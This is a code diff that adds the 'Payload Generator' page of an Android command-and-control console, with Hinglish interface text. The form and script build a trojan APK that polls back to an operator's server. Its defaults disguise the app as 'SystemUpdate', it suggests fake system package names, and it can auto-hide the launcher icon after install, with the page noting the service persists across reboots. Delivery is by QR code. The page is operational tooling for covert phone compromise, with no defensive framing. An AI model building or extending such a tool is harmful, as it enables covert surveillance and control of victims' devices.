@@ -1,0 +1,130 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Android C2 - Payload Generator</title>
+<link rel="stylesheet" href="/static/style.css">
+</head>
+<body>
+<header>
+    <h1>Android<span>C2</span> Console</h1>
+    <nav>
+        <a href="/">Dashboard</a>
+        <a href="/payload" class="active">Payload Generator</a>
+    </nav>
+</header>
+<main>
+    <div class="grid-2">
+        <div>
+            <div class="panel">
+                <h3>APK Payload Generator</h3>
+                <form id="genForm">
+                    <label>Server IP (PC ka LAN IP - phone isi se connect hoga)</label>
+                    <input type="text" id="f_ip" value="{{ server_ip }}" placeholder="192.168.1.5">
+                    <div class="row-2">
+                        <div>
+                            <label>Port</label>
+                            <input type="number" id="f_port" value="{{ server_port }}" min="1" max="65535">
+                        </div>
+                        <div>
+                            <label>Poll Interval (seconds)</label>
+                            <input type="number" id="f_interval" value="10" min="2" max="120">
+                        </div>
+                    </div>
+                    <label>App Name (phone par dikhega)</label>
+                    <input type="text" id="f_name" value="SystemUpdate" maxlength="40" placeholder="SystemUpdate">
+                    <label>Package Name (unique rakhein)</label>
+                    <input type="text" id="f_pkg" value="com.hacker.c2" placeholder="com.example.agent">
+                    <div class="small muted mb">Tip: Play Store par koi bhi random package name ka idea le sakte hain, e.g. com.system.update</div>
+                    <label class="check"><input type="checkbox" id="f_autohide"> Install ke 6 second baad app icon auto-hide (launcher se gayab)</label>
+                    <div class="small muted mb">Jab icon hidden ho, wapas laane ke liye: Settings → Apps → ye app → Open (ya phone reboot hone par service khud chalti hai).</div>
+                    <button type="submit" class="btn primary block" id="btnGen">GENERATE APK</button>
+                </form>
+            </div>
+            <div class="panel" id="qrPanel" style="display:none">
+                <h3>Phone par install karein (QR scan)</h3>
+                <div class="center"><img id="qrImg" alt="QR" style="max-width:230px"></div>
+                <p class="small muted center">Same WiFi par phone se ye QR scan karein ya link kholein. Download ke baad APK ko "Install unknown apps" ki permission deni hogi.</p>
+            </div>
+        </div>
+        <div>
+            <div class="panel">
+                <h3>Build Log</h3>
+                <pre id="jobLog" class="log">Abhi koi build nahi. Form bharein aur GENERATE APK dabayein.</pre>
+                <div id="jobDone" style="display:none" class="mt">
+                    <a id="dlLink" class="btn success block" href="#">DOWNLOAD APK</a>
+                    <div class="small muted center mt" id="dlSize"></div>
+                </div>
+            </div>
+        </div>
+    </div>
+</main>
+<script src="/static/app.js"></script>
+<script>
+let pollTimer = null;
+
+function setLog(lines) {
+    document.getElementById("jobLog").textContent = lines.length ? lines.join("\n") : "Working...";
+    const el = document.getElementById("jobLog");
+    el.scrollTop = el.scrollHeight;
+}
+
+async function pollJob(jobId) {
+    try {
+        const j = await api("/api/payload/status/" + jobId);
+        setLog(j.log || []);
+        if (j.status === "done") {
+            clearInterval(pollTimer);
+            const base = "http://" + document.getElementById("f_ip").value.trim() + ":" + document.getElementById("f_port").value.trim();
+            const url = base + j.download_url;
+            document.getElementById("dlLink").href = url;
+            document.getElementById("dlSize").textContent = (j.size / 1024).toFixed(1) + " KB - " + j.filename;
+            document.getElementById("jobDone").style.display = "block";
+            try {
+                const res = await fetch("/api/qr/svg?url=" + encodeURIComponent(url));
+                const data = await res.text();
+                if (res.ok && data.startsWith("data:image/svg+xml")) {
+                    document.getElementById("qrImg").src = data;
+                    document.getElementById("qrPanel").style.display = "block";
+                }
+            } catch (e) { /* QR optional */ }
+            showToast("APK ready!");
+        } else if (j.status === "error") {
+            clearInterval(pollTimer);
+            setLog((j.log || []).concat(["BUILD FAILED: " + j.error]));
+            showToast("Build failed");
+        }
+    } catch (e) {
+        clearInterval(pollTimer);
+        setLog(["Poll error: " + e.message]);
+    }
+}
+
+document.getElementById("genForm").addEventListener("submit", async e => {
+    e.preventDefault();
+    const body = {
+        server_ip: document.getElementById("f_ip").value.trim(),
+        port: parseInt(document.getElementById("f_port").value, 10),
+        app_name: document.getElementById("f_name").value.trim() || "SystemUpdate",
+        package: document.getElementById("f_pkg").value.trim() || "com.hacker.c2",
+        poll_interval: parseInt(document.getElementById("f_interval").value, 10) || 10,
+        auto_hide: document.getElementById("f_autohide").checked ? "true" : "false"
+    };
+    document.getElementById("btnGen").disabled = true;
+    document.getElementById("btnGen").textContent = "BUILDING...";
+    document.getElementById("jobDone").style.display = "none";
+    document.getElementById("qrPanel").style.display = "none";
+    try {
+        const r = await api("/api/payload/generate", { method: "POST", body: JSON.stringify(body) });
+        setLog(["Build started (job " + r.job_id + ")..."]);
+        pollTimer = setInterval(() => pollJob(r.job_id), 1500);
+    } catch (err) {
+        setLog(["Error: " + err.message]);
+        document.getElementById("btnGen").disabled = false;
+        document.getElementById("btnGen").textContent = "GENERATE APK";
+    }
+});
+</script>
+</body>
+</html>
